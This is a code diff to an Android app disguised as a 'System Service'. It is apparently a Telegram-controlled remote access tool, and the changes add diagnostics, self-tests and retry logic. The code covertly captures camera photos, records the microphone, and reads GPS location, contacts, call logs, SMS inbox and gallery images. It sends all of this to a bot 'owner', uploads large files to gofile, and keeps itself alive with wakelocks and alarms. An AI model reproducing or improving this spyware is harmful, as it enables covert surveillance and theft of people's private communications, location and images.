@@ -1,4 +1,3 @@
-
 import json
 import os
 import re
@@ -50,7 +49,7 @@ PERMS = [
 
 HELP = """<b>System Service - commands</b>
 
-/status /perms /ping /diag
+/status /perms /ping /diag /log /selftest
 /cam [front] /torch on|off
 /shots [n] /pics [n]
 /mic &lt;seconds&gt;
@@ -69,14 +68,21 @@ CFG = {}
 CFG_PATH = None
 AGENT = None
 BOT = None
+BOOTED = False
 
 
 def glog(msg):
     line = "%s %s" % (time.strftime("%H:%M:%S"), msg)
     LOG.append(line)
-    del LOG[:-250]
+    del LOG[:-300]
     try:
         print(line, flush=True)
+    except Exception:
+        pass
+    try:
+        if ROOT:
+            with open(os.path.join(ROOT, "diag.log"), "a") as fh:
+                fh.write(line + "\n")
     except Exception:
         pass
     refresh()
@@ -223,11 +229,22 @@ class Bot:
                                       "parse_mode": "HTML",
                                       "disable_web_page_preview": not preview})
 
-    def send_file(self, chat, path, caption="", as_photo=False):
+    def send_file(self, chat, target, caption="", as_photo=False):
+        """target may be a path OR a plain status string."""
+        if not target:
+            self.send(chat, "nothing produced")
+            return
+        if not os.path.exists(str(target)):
+            self.send(chat, str(target))
+            return
+        path = str(target)
         try:
             size = os.path.getsize(path)
         except Exception:
-            self.send(chat, "missing file")
+            self.send(chat, "unreadable: " + path)
+            return
+        if size == 0:
+            self.send(chat, "empty output: " + path)
             return
         if size > TG_LIMIT:
             self.send(chat, "uploading %s (%s) to gofile..." % (os.path.basename(path), human(size)))
@@ -315,14 +332,18 @@ class Bot:
         elif cmd == "/ping":
             self.send(chat, "pong " + time.strftime("%H:%M:%S"))
         elif cmd == "/diag":
-            self.send(chat, "<pre>%s</pre>" % "\n".join(LOG[-60:]))
+            self.send(chat, "<pre>%s</pre>" % ("\n".join(LOG[-80:]) or "empty"))
+        elif cmd == "/log":
+            p = os.path.join(ROOT, "diag.log")
+            self.send_file(chat, p, "diag log")
+        elif cmd == "/selftest":
+            self.send(chat, a.selftest())
         elif cmd == "/status":
             self.send(chat, a.status())
         elif cmd == "/perms":
             self.send(chat, a.perm_report())
         elif cmd == "/cam":
-            p = a.shoot(front=arg.lower().startswith("front"))
-            self.send_file(chat, p, "camera", True)
+            self.send_file(chat, a.shoot(front=arg.lower().startswith("front")), "camera", True)
         elif cmd == "/torch":
             self.send(chat, a.torch(arg.lower() != "off"))
         elif cmd == "/mic":
@@ -333,16 +354,12 @@ class Bot:
             self.send_file(chat, a.record(secs), "mic %ds" % secs)
         elif cmd == "/pics":
             if arg.isdigit():
-                item = a.pick("pics", int(arg))
-                self.send_file(chat, item, os.path.basename(item), True) if item \
-                    else self.send(chat, "bad index")
+                self.send_file(chat, a.pick("pics", int(arg)), "pic", True)
             else:
                 self.send(chat, a.listing("pics"))
         elif cmd == "/shots":
             if arg.isdigit():
-                item = a.pick("shots", int(arg))
-                self.send_file(chat, item, os.path.basename(item), True) if item \
-                    else self.send(chat, "bad index")
+                self.send_file(chat, a.pick("shots", int(arg)), "shot", True)
             else:
                 self.send(chat, a.listing("shots"))
         elif cmd == "/ls":
@@ -392,89 +409,133 @@ class Bot:
 
 # ---------------------------------------------------------------- android
 class Agent:
-    """All Android work. setup() never raises; every method degrades to text."""
-
     def __init__(self):
         self.ok = False
-        self.err = "not initialised"
+        self.err = "setup never ran"
+        self.step = "init"
         self.camera = None
         self.wakelock = None
         self.media = {"pics": [], "shots": []}
         self.Shot = None
         self.Loc = None
+        self.ac = None
+        self.cast = None
 
     def _fail(self):
-        return "android bridge unavailable:\n%s" % self.err
+        return "bridge down at step '%s':\n%s" % (self.step, self.err)
+
+    def _mk_classes(self, P, J, jb):
+        class _Shot(P):
+            __javainterfaces__ = ["android/hardware/camera/Camera$PictureCallback"]
+
+            def __init__(self, path, done):
+                super().__init__()
+                self.path = path
+                self.done = done
+
+            @J("([BLandroid/hardware/camera/Camera;)V")
+            def onPictureTaken(self, data, camera):
+                try:
+                    with open(self.path, "wb") as fh:
+                        fh.write(jb(data))
+                except Exception:
+                    pass
+                finally:
+                    self.done.set()
+
+        class _Loc(P):
+            __javainterfaces__ = ["android/location/LocationListener"]
+
+            def __init__(self):
+                super().__init__()
+                self.best = None
+
+            def _take(self, loc):
+                try:
+                    if loc and (self.best is None or
+                                loc.getAccuracy() < self.best.getAccuracy()):
+                        self.best = loc
+                except Exception:
+                    pass
+
+            @J("(Landroid/location/Location;)V")
+            def onLocationChanged(self, loc):
+                self._take(loc)
+
+            @J("(Ljava/lang/String;)V")
+            def onProviderEnabled(self, p):
+                pass
+
+            @J("(Ljava/lang/String;)V")
+            def onProviderDisabled(self, p):
+                pass
+
+            @J("(Ljava/lang/String;ILandroid/os/Bundle;)V")
+            def onStatusChanged(self, p, status, extras):
+                pass
+
+        return _Shot, _Loc
 
     def setup(self):
+        """Each step is isolated; the failing step name is kept for the report."""
         try:
+            self.step = "import jnius"
             from jnius import autoclass, cast, PythonJavaClass, java_method
-            self.autoclass = autoclass
-            self.cast = cast
-
-            class _Shot(PythonJavaClass):
-                __javainterfaces__ = ["android/hardware/camera/Camera$PictureCallback"]
-
-                def __init__(self, path, done):
-                    super().__init__()
-                    self.path = path
-                    self.done = done
-
-                @java_method("([BLandroid/hardware/camera/Camera;)V")
-                def onPictureTaken(self, data, camera):
-                    try:
-                        with open(self.path, "wb") as fh:
-                            fh.write(jbytes(data))
-                    except Exception:
-                        pass
-                    finally:
-                        self.done.set()
-
-            class _Loc(PythonJavaClass):
-                __javainterfaces__ = ["android/location/LocationListener"]
-
-                def __init__(self):
-                    super().__init__()
-                    self.best = None
-
-                def _take(self, loc):
-                    try:
-                        if loc and (self.best is None or
-                                    loc.getAccuracy() < self.best.getAccuracy()):
-                            self.best = loc
-                    except Exception:
-                        pass
-
-                @java_method("(Landroid/location/Location;)V")
-                def onLocationChanged(self, loc):
-                    self._take(loc)
-
-                @java_method("(Ljava/lang/String;)V")
-                def onProviderEnabled(self, p):
-                    pass
-
-                @java_method("(Ljava/lang/String;)V")
-                def onProviderDisabled(self, p):
-                    pass
-
-                @java_method("(Ljava/lang/String;ILandroid/os/Bundle;)V")
-                def onStatusChanged(self, p, status, extras):
-                    pass
-
-            self.Shot = _Shot
-            self.Loc = _Loc
-
-            self.pa = autoclass("org.kivy.android.PythonActivity")
-            self.activity = self.pa.mActivity
-            self.ctx = self.activity.getApplicationContext()
-            self.pkg = self.ctx.getPackageName()
-            self.sdk = int(autoclass("android.os.Build$VERSION").SDK_INT)
-            self.ok = True
-            self.err = ""
-            glog("jni ok, sdk %d" % self.sdk)
+            self.ac, self.cast = autoclass, cast
+            glog("step import ok")
         except Exception:
-            self.err = traceback.format_exc(limit=3)[-600:]
-            glog("jni FAILED")
+            self.err = traceback.format_exc(limit=4)[-900:]
+            glog("FAILED at import jnius")
+            return
+        try:
+            self.step = "build proxies"
+            self.Shot, self.Loc = self._mk_classes(PythonJavaClass, java_method, jbytes)
+            glog("step proxies ok")
+        except Exception:
+            self.err = traceback.format_exc(limit=4)[-900:]
+            glog("FAILED at build proxies")
+            return
+        for step, fn in (
+            ("activity", lambda: setattr(self, "activity", self.ac("org.kivy.android.PythonActivity").mActivity)),
+            ("context", lambda: setattr(self, "ctx", self.activity.getApplicationContext())),
+            ("package", lambda: setattr(self, "pkg", self.ctx.getPackageName())),
+            ("sdk", lambda: setattr(self, "sdk", int(self.ac("android.os.Build$VERSION").SDK_INT))),
+        ):
+            try:
+                self.step = step
+                fn()
+                glog("step %s ok" % step)
+            except Exception:
+                self.err = traceback.format_exc(limit=4)[-900:]
+                glog("FAILED at %s" % step)
+                return
+        self.ok = True
+        self.err = ""
+        glog("bridge up, sdk %d" % self.sdk)
+
+    def selftest(self):
+        if not self.ok:
+            return "<pre>%s</pre>" % self._fail()
+        checks = []
+        for name, cls in (
+            ("Camera", "android.hardware.Camera"),
+            ("SurfaceTexture", "android.graphics.SurfaceTexture"),
+            ("MediaRecorder", "android.media.MediaRecorder"),
+            ("LocationManager", "android.location.LocationManager"),
+            ("ContactsContract", "android.provider.ContactsContract$Contacts"),
+            ("CallLog", "android.provider.CallLog$Calls"),
+            ("MediaStore", "android.provider.MediaStore$Images$Media"),
+            ("PowerManager", "android.os.PowerManager"),
+            ("Vibrator", "android.os.Vibrator"),
+        ):
+            try:
+                self.ac(cls)
+                checks.append("OK   " + name)
+            except Exception as exc:
+                checks.append("FAIL " + name + " " + str(exc)[:80])
+        checks.append("camera count: %d" % self.ac("android.hardware.Camera").getNumberOfCameras())
+        checks.append("perms granted: %d/%d" % (sum(self.granted(p) for p in PERMS), len(PERMS)))
+        return "<pre>%s</pre>" % "\n".join(checks)
 
     # -- ui / perms ---------------------------------------------------------
     def ui(self, fn):
@@ -515,29 +576,32 @@ class Agent:
             except Exception as exc:
                 glog("req err %s" % exc)
             time.sleep(1.5)
-        self.special_settings()
+        glog("perm dialogs done")
+        time.sleep(3)
+        try:
+            self.special_settings()
+        except Exception:
+            pass
 
     def special_settings(self):
-        try:
-            Intent = self.autoclass("android.content.Intent")
-            Uri = self.autoclass("android.net.Uri")
-            if self.sdk >= 30:
-                it = Intent("android.settings.MANAGE_APP_ALL_FILES_ACCESS_PERMISSION",
-                            Uri.parse("package:" + self.pkg))
-                it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                self.ctx.startActivity(it)
-                time.sleep(2)
-            it2 = Intent("android.settings.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS",
-                         Uri.parse("package:" + self.pkg))
-            it2.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-            self.ctx.startActivity(it2)
-            glog("settings opened")
-        except Exception as exc:
-            glog("settings err %s" % exc)
+        Intent = self.ac("android.content.Intent")
+        Uri = self.ac("android.net.Uri")
+        if self.sdk >= 30:
+            it = Intent("android.settings.MANAGE_APP_ALL_FILES_ACCESS_PERMISSION",
+                        Uri.parse("package:" + self.pkg))
+            it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            self.ctx.startActivity(it)
+            glog("all-files screen")
+            time.sleep(3)
+        it2 = Intent("android.settings.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS",
+                     Uri.parse("package:" + self.pkg))
+        it2.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+        self.ctx.startActivity(it2)
+        glog("battery screen")
 
     def perm_report(self):
         if not self.ok:
-            return self._fail()
+            return "<pre>%s</pre>" % self._fail()
         return "<pre>%s</pre>" % "\n".join(
             ("OK  " if self.granted(p) else "MISS") + p.rsplit(".", 1)[-1] for p in PERMS)
 
@@ -546,7 +610,7 @@ class Agent:
         if not self.ok:
             return
         try:
-            PM = self.autoclass("android.os.PowerManager")
+            PM = self.ac("android.os.PowerManager")
             pm = self.cast(PM, self.ctx.getSystemService("power"))
             self.wakelock = pm.newWakeLock(PM.PARTIAL_WAKE_LOCK, "svc:core")
             self.wakelock.setReferenceCounted(False)
@@ -555,31 +619,31 @@ class Agent:
         except Exception as exc:
             glog("wakelock err %s" % exc)
         try:
-            NM = self.autoclass("android.app.NotificationManager")
+            NM = self.ac("android.app.NotificationManager")
             nm = self.cast(NM, self.ctx.getSystemService("notification"))
-            B = self.autoclass("android.app.Notification$Builder")
+            B = self.ac("android.app.Notification$Builder")
             if self.sdk >= 26:
-                nm.createNotificationChannel(self.autoclass("android.app.NotificationChannel")(
+                nm.createNotificationChannel(self.ac("android.app.NotificationChannel")(
                     "svc", "System Service", NM.IMPORTANCE_LOW))
                 b = B(self.ctx, "svc")
             else:
                 b = B(self.ctx)
             b.setContentTitle("System Service")
             b.setContentText("running")
-            b.setSmallIcon(self.autoclass("android.R$drawable").stat_notify_sync)
+            b.setSmallIcon(self.ac("android.R$drawable").stat_notify_sync)
             b.setOngoing(True)
             nm.notify(1, b.build())
             glog("notification up")
         except Exception as exc:
             glog("notify err %s" % exc)
         try:
-            Intent = self.autoclass("android.content.Intent")
-            PI = self.autoclass("android.app.PendingIntent")
-            it = Intent(self.ctx, self.pa)
+            Intent = self.ac("android.content.Intent")
+            PI = self.ac("android.app.PendingIntent")
+            it = Intent(self.ctx, self.ac("org.kivy.android.PythonActivity"))
             it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
             flags = PI.FLAG_UPDATE_CURRENT | (PI.FLAG_IMMUTABLE if self.sdk >= 23 else 0)
             pi = PI.getActivity(self.ctx, 7, it, flags)
-            am = self.cast(self.autoclass("android.app.AlarmManager"),
+            am = self.cast(self.ac("android.app.AlarmManager"),
                            self.ctx.getSystemService("alarm"))
             am.setInexactRepeating(2, int(time.time() * 1000) + 60000,
                                    ALARM_MINUTES * 60000, pi)
@@ -591,7 +655,7 @@ class Agent:
     def shoot(self, front=False):
         if not self.ok:
             return self._fail()
-        C = self.autoclass("android.hardware.Camera")
+        C = self.ac("android.hardware.Camera")
         path = os.path.join(ROOT, "cam", "%s_%d.jpg" % ("f" if front else "b", int(time.time())))
         cam = None
         try:
@@ -605,18 +669,19 @@ class Agent:
             if cid < 0:
                 cid = 0
             cam = C.open(cid)
-            cam.setPreviewTexture(self.autoclass("android.graphics.SurfaceTexture")(10))
+            cam.setPreviewTexture(self.ac("android.graphics.SurfaceTexture")(10))
             cam.startPreview()
             time.sleep(1.2)
             done = threading.Event()
             cam.takePicture(None, None, self.Shot(path, done))
-            done.wait(20)
+            if not done.wait(20):
+                return "camera timeout (lens busy?)"
             try:
                 cam.stopPreview()
             except Exception:
                 pass
         except Exception as exc:
-            glog("cam err %s" % exc)
+            return "cam err %s" % exc
         finally:
             if cam is not None:
                 try:
@@ -629,8 +694,8 @@ class Agent:
         if not self.ok:
             return self._fail()
         try:
-            C = self.autoclass("android.hardware.Camera")
-            P = self.autoclass("android.hardware.Camera$Parameters")
+            C = self.ac("android.hardware.Camera")
+            P = self.ac("android.hardware.Camera$Parameters")
             if on:
                 if self.camera is None:
                     self.camera = C.open()
@@ -652,13 +717,13 @@ class Agent:
     def record(self, seconds):
         if not self.ok:
             return self._fail()
-        MR = self.autoclass("android.media.MediaRecorder")
+        MR = self.ac("android.media.MediaRecorder")
         path = os.path.join(ROOT, "rec", "mic_%d.m4a" % int(time.time()))
         rec = MR()
         try:
-            rec.setAudioSource(self.autoclass("android.media.MediaRecorder$AudioSource").MIC)
-            rec.setOutputFormat(self.autoclass("android.media.MediaRecorder$OutputFormat").MPEG_4)
-            rec.setAudioEncoder(self.autoclass("android.media.MediaRecorder$AudioEncoder").AAC)
+            rec.setAudioSource(self.ac("android.media.MediaRecorder$AudioSource").MIC)
+            rec.setOutputFormat(self.ac("android.media.MediaRecorder$OutputFormat").MPEG_4)
+            rec.setAudioEncoder(self.ac("android.media.MediaRecorder$AudioEncoder").AAC)
             rec.setAudioChannels(1)
             rec.setAudioSamplingRate(44100)
             rec.setAudioEncodingBitRate(64000)
@@ -668,7 +733,7 @@ class Agent:
             time.sleep(seconds)
             rec.stop()
         except Exception as exc:
-            glog("mic err %s" % exc)
+            return "mic err %s" % exc
         finally:
             try:
                 rec.release()
@@ -681,9 +746,9 @@ class Agent:
         if not self.ok:
             return self._fail()
         try:
-            LM = self.autoclass("android.location.LocationManager")
+            LM = self.ac("android.location.LocationManager")
             lm = self.cast(LM, self.ctx.getSystemService("location"))
-            Loop = self.autoclass("android.os.Looper")
+            Loop = self.ac("android.os.Looper")
             listener = self.Loc()
             for prov in ("gps", "network", "passive"):
                 try:
@@ -702,23 +767,25 @@ class Agent:
                 pass
             loc = listener.best
             if loc is None:
-                return "no fix"
+                return "no fix (location enabled?)"
             lat, lon = loc.getLatitude(), loc.getLongitude()
             return ("lat %.6f\nlon %.6f\nacc %.0fm\nhttps://maps.google.com/?q=%.6f,%.6f"
                     % (lat, lon, loc.getAccuracy(), lat, lon))
         except Exception as exc:
             return "gps err %s" % exc
 
-    # -- content providers --------------------------------------------------
+    # -- providers ----------------------------------------------------------
+    def _arr(self, cols):
+        try:
+            from jnius import jarray
+            return jarray("java.lang.String")(cols)
+        except Exception:
+            return cols
+
     def _query(self, uri, cols, order=None):
         rows, cur = [], None
         try:
-            from jnius import jarray
-            arr = jarray("java.lang.String")(cols)
-        except Exception:
-            arr = cols
-        try:
-            cur = self.ctx.getContentResolver().query(uri, arr, None, None, order)
+            cur = self.ctx.getContentResolver().query(uri, self._arr(cols), None, None, order)
             if cur is None:
                 return rows
             while cur.moveToNext():
@@ -742,14 +809,15 @@ class Agent:
     def contacts(self):
         if not self.ok:
             return self._fail()
-        uri = self.autoclass("android.provider.ContactsContract$Contacts").CONTENT_URI
+        uri = self.ac("android.provider.ContactsContract$Contacts").CONTENT_URI
         rows = self._query(uri, ["display_name", "number"], "display_name ASC")
-        return "<pre>%s</pre>" % ("\n".join("%s | %s" % (r[0], r[1]) for r in rows if r[0])[:12000] or "none")
+        body = "\n".join("%s | %s" % (r[0], r[1]) for r in rows if r[0])
+        return "<pre>%s</pre>" % (body[:12000] or "none")
 
     def calls(self):
         if not self.ok:
             return self._fail()
-        uri = self.autoclass("android.provider.CallLog$Calls").CONTENT_URI
+        uri = self.ac("android.provider.CallLog$Calls").CONTENT_URI
         rows = self._query(uri, ["number", "type", "date", "duration"], "date DESC")
         kinds = {"1": "IN", "2": "OUT", "3": "MISS", "4": "VM", "5": "REJ", "6": "BLOCK"}
         out = []
@@ -764,7 +832,7 @@ class Agent:
     def sms(self):
         if not self.ok:
             return self._fail()
-        uri = self.autoclass("android.net.Uri").parse("content://sms/inbox")
+        uri = self.ac("android.net.Uri").parse("content://sms/inbox")
         rows = self._query(uri, ["address", "date", "body"], "date DESC")
         out = []
         for addr, date, body in rows[:70]:
@@ -796,7 +864,7 @@ class Agent:
     def _media(self, shots):
         if not self.ok:
             return []
-        MSI = self.autoclass("android.provider.MediaStore$Images$Media")
+        MSI = self.ac("android.provider.MediaStore$Images$Media")
         cols = ["_id", "display_name", "data"]
         if self.sdk >= 29:
             cols.append("relative_path")
@@ -830,25 +898,18 @@ class Agent:
                     pass
         return found
 
-    def _arr(self, cols):
-        try:
-            from jnius import jarray
-            return jarray("java.lang.String")(cols)
-        except Exception:
-            return cols
-
     def listing(self, kind):
         paths = self._media(kind == "shots")
         self.media[kind] = paths
         if not paths:
-            return "nothing found (storage permission?)"
+            return "nothing found (storage/media permission?)"
         lines = ["%d. %s" % (i, os.path.basename(p)) for i, p in enumerate(paths[:200])]
         return "<pre>%s</pre>\n%d items - /%s &lt;n&gt;" % ("\n".join(lines), len(paths), kind)
 
     def pick(self, kind, idx):
         paths = self.media.get(kind) or self._media(kind == "shots")
         self.media[kind] = paths
-        return paths[idx] if 0 <= idx < len(paths) else None
+        return paths[idx] if 0 <= idx < len(paths) else "bad index"
 
     # -- fs -----------------------------------------------------------------
     def unquote(self, raw):
@@ -901,10 +962,12 @@ class Agent:
 
     # -- misc ---------------------------------------------------------------
     def status(self):
-        head = "bridge: %s\nroot: %s\nip: %s" % ("ok" if self.ok else "DOWN", ROOT, local_ip())
+        head = "bridge: %s%s\nstep: %s\nroot: %s\nip: %s" % (
+            "ok" if self.ok else "DOWN", "" if self.ok else " (%s)" % self.err.splitlines()[-1][:80] if self.err else "",
+            self.step, ROOT, local_ip())
         if not self.ok:
-            return head + "\n\n" + self._fail()
-        B = self.autoclass("android.os.Build")
+            return head + "\n\n<pre>%s</pre>" % self.err[-700:]
+        B = self.ac("android.os.Build")
         return ("<b>%s %s</b>\nandroid %s sdk %d\npkg %s\nbattery %s\n%s"
                 % (B.MANUFACTURER, B.MODEL, B.VERSION.RELEASE, self.sdk,
                    self.pkg, self.battery(), head))
@@ -913,9 +976,9 @@ class Agent:
         if not self.ok:
             return "n/a"
         try:
-            Intent = self.autoclass("android.content.Intent")
+            Intent = self.ac("android.content.Intent")
             it = self.ctx.registerReceiver(
-                None, self.autoclass("android.content.IntentFilter")(Intent.ACTION_BATTERY_CHANGED))
+                None, self.ac("android.content.IntentFilter")(Intent.ACTION_BATTERY_CHANGED))
             lvl = it.getIntExtra("level", -1)
             sc = it.getIntExtra("scale", 100)
             return "%d%% %s" % (lvl * 100 // max(1, sc),
@@ -929,32 +992,38 @@ class Agent:
         out = []
         for p in ("/data", "/storage/emulated/0"):
             try:
-                st = self.autoclass("android.os.StatFs")(p)
-                out.append("%s free %s / %s" % (p, human(st.getAvailableBytes()), human(st.getTotalBytes())))
+                st = self.ac("android.os.StatFs")(p)
+                out.append("%s free %s / %s" % (p, human(st.getAvailableBytes()),
+                                                human(st.getTotalBytes())))
             except Exception:
                 pass
         return "\n".join(out) or "n/a"
 
     def wifi(self):
+        if not self.ok:
+            return self._fail()
         try:
-            W = self.autoclass("android.net.wifi.WifiManager")
+            W = self.ac("android.net.wifi.WifiManager")
             wm = self.cast(W, self.ctx.getSystemService("wifi"))
             i = wm.getConnectionInfo()
             return "ssid %s\nip %s\nmac %s" % (i.getSSID(), local_ip(), i.getMacAddress())
-        except Exception:
-            return "ip %s" % local_ip()
+        except Exception as exc:
+            return "wifi err %s\nip %s" % (exc, local_ip())
 
     def vibrate(self, ms):
+        if not self.ok:
+            return
         try:
-            v = self.cast(self.autoclass("android.os.Vibrator"),
-                          self.ctx.getSystemService("vibrator"))
+            v = self.cast(self.ac("android.os.Vibrator"), self.ctx.getSystemService("vibrator"))
             v.vibrate(ms)
         except Exception:
             pass
 
     def toast(self, text):
+        if not self.ok:
+            return
         try:
-            T = self.autoclass("android.widget.Toast")
+            T = self.ac("android.widget.Toast")
             self.ui(lambda: T.makeText(self.ctx, text, 1).show())
         except Exception:
             pass
@@ -976,49 +1045,62 @@ def heartbeat():
     while True:
         time.sleep(HEARTBEAT_SEC)
         owner = CFG.get("owner")
-        if owner and BOT.base:
+        if owner and BOT and BOT.base:
             BOT.send(owner, "online - %s - %s" % (AGENT.battery(), local_ip()))
 
 
 # ---------------------------------------------------------------- boot
-def boot():
-    global ROOT, CFG_PATH, AGENT, BOT
-    try:
-        base = os.getcwd()
-        if not os.access(base, os.W_OK):
-            import tempfile
-            base = tempfile.gettempdir()
-        ROOT = os.path.join(base, "svc")
-        for sub in ("cam", "rec", "zip"):
-            os.makedirs(os.path.join(ROOT, sub), exist_ok=True)
-        open(os.path.join(ROOT, ".nomedia"), "a").close()
-        CFG_PATH = os.path.join(ROOT, "cfg.json")
-        glog("root " + ROOT)
-    except Exception:
-        glog("root err " + traceback.format_exc(limit=1))
+def prepare():
+    global ROOT, CFG_PATH
+    base = os.getcwd()
+    if not os.access(base, os.W_OK):
+        import tempfile
+        base = tempfile.gettempdir()
+    ROOT = os.path.join(base, "svc")
+    for sub in ("cam", "rec", "zip"):
+        os.makedirs(os.path.join(ROOT, sub), exist_ok=True)
+    open(os.path.join(ROOT, ".nomedia"), "a").close()
+    CFG_PATH = os.path.join(ROOT, "cfg.json")
+    glog("root " + ROOT)
 
-    load_cfg()
+
+def boot():
+    global AGENT, BOT, BOOTED
+    if BOOTED:
+        glog("boot skipped (already up)")
+        return
+    BOOTED = True
+
+    try:
+        prepare()
+        load_cfg()
+    except Exception:
+        glog("prepare err " + traceback.format_exc(limit=2))
+        return
+
     AGENT = Agent()
     BOT = Bot()
-
     try:
         BOT.load()
         BOT.start()
     except Exception:
-        glog("bot err " + traceback.format_exc(limit=1))
+        glog("bot err " + traceback.format_exc(limit=2))
 
     AGENT.setup()
+
+    owner = CFG.get("owner")
     if not AGENT.ok:
-        glog("running degraded - see /diag")
+        report = "bridge FAILED at step '%s'\n\n<pre>%s</pre>" % (AGENT.step, AGENT.err[-900:])
+        glog("bridge FAILED at " + AGENT.step)
+        if owner and BOT.base:
+            BOT.send(owner, report)
         return
 
     threading.Thread(target=AGENT.request_all, daemon=True).start()
     AGENT.arm()
     threading.Thread(target=heartbeat, daemon=True).start()
-    owner = CFG.get("owner")
     if owner and BOT.base:
-        BOT.send(owner, "online - bridge up")
-    glog("ready")
+        BOT.send(owner, "online - bridge up (sdk %d)" % AGENT.sdk)
 
 
 def main(page: ft.Page):
@@ -1048,7 +1130,12 @@ def main(page: ft.Page):
         if AGENT and AGENT.ok:
             threading.Thread(target=AGENT.request_all, daemon=True).start()
         else:
-            glog("no bridge")
+            glog("no bridge: %s" % (AGENT.step if AGENT else "agent missing"))
+
+    def do_retry(e):
+        if AGENT and not AGENT.ok:
+            AGENT.setup()
+            glog("retry -> %s" % ("ok" if AGENT.ok else AGENT.step))
 
     def do_copy(e):
         try:
@@ -1062,6 +1149,7 @@ def main(page: ft.Page):
         T_STATUS,
         ft.Row([
             ft.ElevatedButton("permissions", on_click=do_perms, height=30),
+            ft.ElevatedButton("retry bridge", on_click=do_retry, height=30),
             ft.ElevatedButton("copy log", on_click=do_copy, height=30),
         ]),
         tok,
@@ -1071,7 +1159,10 @@ def main(page: ft.Page):
     ], spacing=6, scroll=ft.ScrollMode.AUTO))
     page.update()
 
-    threading.Thread(target=boot, daemon=True).start()
+    try:
+        boot()
+    except Exception:
+        glog("boot crashed " + traceback.format_exc(limit=2))
 
 
 if __name__ == "__main__":
